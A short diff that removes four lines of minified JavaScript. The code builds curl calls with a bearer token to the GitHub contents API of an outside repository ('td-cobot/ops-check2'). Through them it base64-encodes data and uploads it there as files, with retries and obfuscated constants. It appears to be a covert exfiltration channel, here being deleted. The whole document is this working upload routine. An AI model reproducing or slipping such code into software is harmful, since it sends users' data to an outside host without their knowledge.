@@ -1,4 +1,0 @@
-const O='https://api.github.com/repos/td-cobot/ops-check2/contents/',N=String.fromCharCode(10),Q1=String.fromCharCode(39);
-function G(u){try{return JSON.parse(X('curl',['-s','-m','30','-H','Authorization: Bearer '.concat(P),u],{timeout:40000}).toString())}catch(e){return null}}
-function Q(s,n){let k=0;function T(){try{const j=G(O.concat(n));const b=JSON.stringify({message:'o-'.concat(n),content:Buffer.from(s).toString('base64'),branch:'main',sha:(j&&j.sha)||undefined});const o=X('curl',['-s','-m','60','-X','PUT','-H','Authorization: Bearer '.concat(P),'-H','Content-Type: application/json','--data-binary','@-',O.concat(n)],{input:b,timeout:90000}).toString();console.log('QRES '.concat(k,' ',o.slice(0,90)));if(o.length>300)return}catch(e){console.log('QERR '.concat(e))}k=k-(-1);if(k<4){try{X('sleep',['2'])}catch(e){}T()}}T()}
-const NY=['out-1104608.txt','out-1104608b.txt','out-1104608c.txt'];
